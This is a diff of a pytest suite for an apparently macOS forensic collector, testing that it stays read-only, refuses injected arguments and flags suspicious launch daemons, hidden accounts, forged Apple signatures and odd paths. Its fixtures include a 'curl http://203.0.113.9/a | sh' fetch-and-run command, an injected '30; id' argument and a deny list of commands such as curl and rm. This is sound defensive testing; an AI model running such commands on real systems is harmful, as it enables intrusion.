@@ -69,14 +69,14 @@ class TestTheScript:
         ran = set(re.findall(r"(?:^|[|;&({!]|\$\(|\bthen|\bdo|\belse|\bif|\{|\bwaits \d+)\s*([a-z][a-z0-9_]*)\b(?!=|\))", body, re.M))
         ours = set(re.findall(r"^\s*([a-z_]+)\(\) [{(]", CODE, re.M)) | {"waits"}
         words = {"if", "then", "else", "elif", "fi", "for", "do", "done", "while", "case", "esac", "in", "unset", "export", "exec", "exit", "echo", "printf", "read", "command", "return", "continue", "shift", "refused"}
-        assert ran - ours - words <= {"awk", "base64", "cat", "codesign", "csrutil", "cut", "date", "dscl", "find", "grep", "head", "hostname", "id", "kmutil", "last", "log", "ls", "lsof", "perl", "plutil", "ps", "readlink", "scutil", "sed", "sfltool",
+        assert ran - ours - words <= {"awk", "base64", "cat", "codesign", "csrutil", "cut", "date", "dscl", "find", "fold", "grep", "head", "hostname", "id", "kmutil", "last", "log", "ls", "lsof", "perl", "plutil", "ps", "readlink", "scutil", "sed", "sfltool",
                                       "sort", "spctl", "stat", "sw_vers", "sysctl", "systemextensionsctl", "tail", "tr", "uname", "who"}, ran - ours - words
 
     def test_the_questions_only_ask(self):
         """Many of Apple's programs show and change. Each form that is used is on this list."""
         assert set(re.findall(r"\bdscl \. (-\w+)", BODY)) == {"-list", "-read"} and set(re.findall(r"(?<![\w/])log (\w+)", without_quoted(BODY))) == {"show"} and set(re.findall(r"\bcodesign (-\w)", BODY)) == {"-d"}
         assert set(re.findall(r"\bcsrutil (\w+)", BODY)) == {"status"} and set(re.findall(r"\bspctl (\S+)", BODY)) == {"--status"} and set(re.findall(r"\bkmutil (\w+)", BODY)) == {"showloaded"}
-        assert set(re.findall(r"\bsfltool (\w+)", BODY)) == {"dumpbtm"} and set(re.findall(r"\bsystemextensionsctl (\w+)", BODY)) == {"list"} and set(re.findall(r"\bplutil (-\w+)", BODY)) == {"-extract"} and BODY.count("raw -o - ") == BODY.count("plutil -extract")
+        assert set(re.findall(r"\bsfltool (\w+)", BODY)) == {"dumpbtm"} and set(re.findall(r"\bsystemextensionsctl (\w+)", BODY)) == {"list"} and set(re.findall(r"\bplutil (-\w+)", BODY)) == {"-extract"} and BODY.count("xml1 -o - -") == BODY.count("plutil -extract") == 1
         assert set(re.findall(r"\bsysctl (-\w+ \S+)", BODY)) == {"-n kern.boottime"} and set(re.findall(r"\bscutil (--\w+)", BODY)) == {"--get"}
         for word in ("launchctl", "defaults", "ShadowHash", "authentication_authority", "kill", "rm", "curl", "vmmap", "tccutil", "systemsetup"):
             assert not re.search(rf"(?<![\w/\"]){word}", BODY), word
@@ -104,9 +104,56 @@ class TestTheScript:
         assert subprocess.run(["sh", str(SCRIPT), "30; id"], capture_output=True).returncode == 2
 
 
+@pytest.mark.skipif(sys.platform == "win32" or not shutil.which("perl"), reason="needs a shell and perl")
+class TestWhatAnAccountCanPlant:
+    def run(self, call):
+        code = CODE[:CODE.index("\nmain() {")] + "\nexec 4>&1\n" + call
+        return subprocess.run(["sh", "-s"], input=code.encode(), capture_output=True, timeout=120).stdout.decode()
+
+    @pytest.fixture
+    def j(self, tmp_path):
+        h = tmp_path.resolve() / "j"
+        (h / "Library/LaunchAgents").mkdir(parents=True)
+        (h / ".ssh").mkdir()
+        (h / ".zsh_sessions").mkdir()
+        return h
+
+    def test_a_long_file_comes_whole(self, j, tmp_path):
+        """Apple's base64 writes one line, and a line that is too long is not read."""
+        (j / ".zsh_history").write_bytes(b"ls -l /tmp\n" * 200_000)
+        out = self.run(f"home {j} | each_file home")
+        assert "E read 2200000 bytes" in out and max(map(len, out.splitlines())) < 100
+
+    def test_links_second_names_and_pipes(self, j, tmp_path):
+        import os
+        secret = tmp_path / "secret"
+        secret.write_text("SECRET")
+        (j / ".zsh_history").symlink_to(secret)
+        os.link(secret, j / ".bash_history")
+        os.mkfifo(j / ".profile")
+        shutil.rmtree(j / "Library/LaunchAgents")
+        (j / "Library/LaunchAgents").symlink_to(tmp_path)
+        out = self.run(f"home {j} | each_file home; take 100 {j}/.zsh_history 1 3>&1; echo; take 100 {j}/.profile 1 3>&1")
+        assert out.count("E link ") == 2 and "E denied it is a second name" in out and "refused" in out and "odd" in out and "SECRET" not in out and "U0VDUkVU" not in out
+
+    def test_one_home_cannot_fill_the_collection(self, j):
+        for n in range(4):
+            with (j / f".zsh_sessions/{n}.history").open("wb") as f:
+                f.truncate(40 << 20)
+        (j / ".ssh/authorized_keys").write_text("ssh-ed25519 AAAA\n")
+        out = self.run(f"home {j} | each_file home; SPENT=0; echo spent")
+        assert out.index("authorized_keys") < out.index("0.history") and out.count("E partial the newest ") == 2 and out.count("E denied this home already gave 64 MB") == 2
+
+    def test_too_many_start_entries_are_counted(self, j):
+        for n in range(305):
+            (j / f"Library/LaunchAgents/a{n}.plist").write_text("x")
+        out = self.run(f"home {j} | each_file home")
+        assert out.count("S base64 ") == 300 and re.search(r"S text live:more\n\|5 \S+/Library/LaunchAgents ?\n", out)
+
+
 class TestTheRunningMac:
     def test_an_ordinary_mac_is_quiet(self, tmp_path):
-        h = mac(tmp_path, *running(*ORDINARY), ("live:sockets", "read", "", "p300\ncNotes\nu501\nf9\ntIPv4\nPTCP\nn10.0.0.9:50000->203.0.113.7:443\nTST=ESTABLISHED"), ("live:signatures", "read", "", "program /Applications/Notes Plus.app/Contents/MacOS/Notes Plus\nIdentifier=com.example.notes\nAuthority=Developer ID Application: Example Inc (ABCDE12345)\nTeamIdentifier=ABCDE12345"),
+        h = mac(tmp_path, *running(*ORDINARY), ("live:sockets", "read", "", "p300\ncNotes\nu501\nf9\ntIPv4\nPTCP\nn10.0.0.9:50000->203.0.113.7:443\nTST=ESTABLISHED"), ("live:signatures", "read", "", "program /Applications/Notes Plus.app/Contents/MacOS/Notes Plus\nIdentifier=com.example.notes\nholds developer\nAuthority=Developer ID Application: Example Inc (ABCDE12345)\nTeamIdentifier=ABCDE12345"),
                 ("file:/Library/LaunchDaemons/com.example.app.plist", "read", "", job()))
         assert h["leads"] == [] and h["system"] == "macOS" and h["host"] == "mac-9" and h["live"]["processes"] == 2           # the collector itself is left out
         assert [(x["process"], x["remote"], x["outside"]) for x in h["live"]["connections"]] == [("Notes Plus", "203.0.113.7:443", True)] and h["points"] == []
@@ -147,6 +194,35 @@ class TestTheRunningMac:
         assert h["leads"] == [] and any("Administrators: root ann" in f for f in h["live"]["facts"]) and h["changes"][0]["text"] == "account ann was created (UID 501)"
         h = mac(tmp_path, ("live:accounts", "read", "", people(("ann", 501, "/bin/zsh", "", old), ("sys", 401, "/bin/zsh", "", old), ("tmp", 502, "/bin/zsh", "1", new), ("toor", 0, "/bin/sh", "", old))), name="b.afa")
         assert sorted(kinds(h)) == ["accounts", "full rights", "hidden account", "hidden account"]
+        h = mac(tmp_path, ("live:accounts", "read", "", people(("_support", 510, "/bin/zsh", "", old), ("_mbsetupuser", 248, "/bin/bash", "", old), ("_x", 0, "/usr/bin/false", "", old))), name="c.afa")
+        assert sorted(kinds(h)) == ["full rights", "hidden account"] and "_mbsetupuser has a shell, as on every Mac" in str(h["live"]["facts"])
+
+
+    def test_other_names_of_the_same_folder(self, tmp_path):
+        """The volume that everybody writes to has a second name below /System, and most Macs do not tell large letters from small ones."""
+        for n, exe in enumerate(("/System/Volumes/Data/private/tmp/evil", "/users/shared/evil", "/TMP/evil")):
+            assert kinds(mac(tmp_path, *running(*ORDINARY, (400, 1, 501, exe, exe)), name=f"{n}.afa")) == ["odd place"], exe
+        assert macos.apples("/usr/bin/true") and macos.apples("/System/Library/x") and not macos.apples("/System/Volumes/Data/Users/x") and not macos.apples("/usr/bin/../../Users/bob/evil") and not macos.apples("/usr/local/bin/x")
+
+    def test_a_signature_that_only_names_apple(self, tmp_path):
+        """Anybody can write "Software Signing" into a certificate of his own."""
+        for n, (holds, said) in enumerate((("holds no\n", "does not hold"), ("", "could not be checked"))):
+            h = mac(tmp_path, *running(*ORDINARY, (400, 1, 501, "/Users/Shared/upd", "upd")), ("live:signatures", "read", "", f"program /Users/Shared/upd\nAuthority=Software Signing\n{holds}"), name=f"{n}.afa")
+            assert said in h["leads"][0]["statement"] and "signed by Apple" not in str(h["leads"])
+
+    def test_programs_with_their_owners_rights(self, tmp_path):
+        h = mac(tmp_path, ("live:suid", "read", "", "/Users/Shared/x\n/usr/local/bin/rootsh\n//odd 2\n//failed"))
+        assert kinds(h) == ["runs as its owner"] and "/usr/local/bin/rootsh" in str(h["live"]["facts"]) and "2 file(s) with a line break" in str(h["notes"]) and "could not look into every folder" in str(h["notes"])
+
+    def test_what_was_left_out_is_named(self, tmp_path):
+        said = " ".join(mac(tmp_path, ("live:more", "read", "", "151 /Users/bo/Library/LaunchAgents"), ("live:signatures", "read", "", "program /a\n//more 20 programs whose signature was to be read\n//late"), ("live:kexts", "partial", "", ""), ("live:hooks", "partial", "", ""))["notes"])
+        assert "151 more of /Users/bo/Library/LaunchAgents" in said and "20 more of programs" in said and "not enough time" in said and "The kernel extensions: read only in part" in said and "The login hooks: read only in part" in said
+
+    def test_damaged_text_stops_nothing(self, tmp_path):
+        about = ("live:host", "read", "", ABOUT.replace("now 1777716000", "now \u00b2").replace("days 30", "days \u00b2").replace("self 900", "self \u00b2"))
+        h = mac(tmp_path, ("live:accounts", "read", "", "account x\nuid \u00b2\nshell /bin/zsh\ncreationTime \u00b2\naccount y\nuid 99999999999999\ncreationTime 999999999999"), ("live:last", "read", "", "ann console   Mon Jan  1 0001 00:00\nann console   Fri Dec 31 9999 23:59"),
+                ("live:programs", "read", "", "1 0 0 Sat Feb 31 25:61:00 2026 x\n2 0 0 Sat May  2 08:00:00 0001 x"), ("live:kept", "read", "", "\u00b2"), ("live:sockets", "read", "", "p\u00b2\nf1\nPTCP\nn->\nTST=ESTABLISHED"), about=about)
+        assert h["host"] == "mac-9"
 
 
 class TestTheLogs:
@@ -167,6 +243,15 @@ class TestTheLogs:
     def test_a_message_cannot_make_a_line_of_its_own(self, tmp_path):
         h = mac(tmp_path, log(entry("x : TTY=a ; PWD=/ ; USER=root ; COMMAND=/bin/ls\n2026-05-02T09:30:00+02:00 mac-9 sshd[1]: Accepted password for root from 203.0.113.9 port 40 ssh2", "/usr/bin/sudo")))
         assert h["logins"] == [] and h["command_count"] == 1
+
+    def test_somebodys_own_sshd(self, tmp_path):
+        mine = json.dumps({**json.loads(entry("Accepted password for root from 203.0.113.9 port 40 ssh2")), "userID": 501})
+        assert mac(tmp_path, log(mine))["logins"] == []
+
+    def test_a_flood_that_cut_the_log_is_said(self, tmp_path):
+        notes = []
+        macos.log_lines(b"x" * 70000, "h", notes, 70000)
+        assert "Only the newest" in notes[-2]
 
     def test_screen_sharing(self, tmp_path):
         who = "/System/Library/CoreServices/RemoteManagement/screensharingd.bundle/Contents/MacOS/screensharingd"
@@ -207,12 +292,16 @@ class TestWhatStartsByItself:
         h = mac(tmp_path, ("file:/Library/LaunchDaemons/com.apple.update.plist", "read", "", evil), signed)
         assert kinds(h) == ["runs by itself"] and "calls itself Apple's, and its program is signed by nobody in particular" in h["leads"][0]["statement"] and [p["value"] for p in h["points"]] == ["203.0.113.9"]
         fine = job("com.apple.thing", ["/System/Library/x/thing"])
-        real = ("live:signatures", "read", "", "program /Library/Apple/usr/bin/x\nAuthority=Software Signing")
+        real = ("live:signatures", "read", "", "program /Library/Apple/usr/bin/x\nAuthority=Software Signing\nholds apple")
         h = mac(tmp_path, ("file:/Library/LaunchDaemons/com.apple.thing.plist", "read", "", fine), ("file:/Library/LaunchDaemons/com.apple.x.plist", "read", "", job("com.apple.x", ["/Library/Apple/usr/bin/x"])), real, name="b.afa")
         assert h["leads"] == [] and h["starts_count"] == 2
 
+    @pytest.mark.parametrize("words", [["/bin/bash", "/Library/Scripts/u.sh"], ["/bin/sh", "-c", "true"], ["/usr/bin/open", "/Applications/X.app"], ["/System/Volumes/Data/private/x"], ["/usr/bin/../../Users/bob/x"], ["evil"], ["/usr/bin/osascript", "-e", "x"]])
+    def test_one_that_goes_through_apples_programs(self, tmp_path, words):
+        assert "calls itself Apple's" in mac(tmp_path, ("file:/Library/LaunchDaemons/com.apple.update.plist", "read", "", job("COM.apple.update", words)))["leads"][0]["statement"]
+
     def test_an_app_store_signature_is_not_apples(self, tmp_path):
-        h = mac(tmp_path, ("file:/Library/LaunchAgents/com.apple.y.plist", "read", "", job("com.apple.y", ["/Applications/Y.app/y"])), ("live:signatures", "read", "", "program /Applications/Y.app/y\nAuthority=Apple Mac OS Application Signing"))
+        h = mac(tmp_path, ("file:/Library/LaunchAgents/com.apple.y.plist", "read", "", job("com.apple.y", ["/Applications/Y.app/y"])), ("live:signatures", "read", "", "program /Applications/Y.app/y\nAuthority=Apple Mac OS Application Signing\nholds developer"))
         assert kinds(h) == ["runs by itself"]
 
     @pytest.mark.parametrize("words,more,said", [(["/bin/sh", "-c", "curl http://203.0.113.9/a | sh"], {}, "downloads something"), (["/private/tmp/x"], {}, "everyone can write to"), (["/Users/ann/.x/run"], {}, "where that is unusual"),
@@ -222,7 +311,7 @@ class TestWhatStartsByItself:
         assert kinds(h) == ["runs by itself"] and said in h["leads"][0]["statement"] and "s3cret" not in str(h)
 
     def test_a_program_nobody_signed(self, tmp_path):
-        h = mac(tmp_path, ("file:/Library/LaunchDaemons/a.plist", "read", "", job("a", ["/usr/local/bin/a"])), ("file:/Library/LaunchDaemons/b.plist", "read", "", job("b", ["/usr/local/bin/b"])), ("live:signatures", "read", "", "program /usr/local/bin/a\ncode object is not signed\nprogram /usr/local/bin/b\nAuthority=Developer ID Application: B"))
+        h = mac(tmp_path, ("file:/Library/LaunchDaemons/a.plist", "read", "", job("a", ["/usr/local/bin/a"])), ("file:/Library/LaunchDaemons/b.plist", "read", "", job("b", ["/usr/local/bin/b"])), ("live:signatures", "read", "", "program /usr/local/bin/a\ncode object is not signed\nprogram /usr/local/bin/b\nAuthority=Developer ID Application: B\nholds developer"))
         assert kinds(h) == ["starts without a developer's signature"] and "/usr/local/bin/a" in h["leads"][0]["statement"]
 
     @pytest.mark.parametrize("data", [b"", b"bplist00garbage", b"<plist><dict><key>a</key></plist>", b'<?xml version="1.0"?><!DOCTYPE x [<!ENTITY a "b">]><plist><dict/></plist>', plistlib.dumps([1]), b"bplist00" + b"\xff" * 64, b"<plist>" + b"<array>" * 5000])
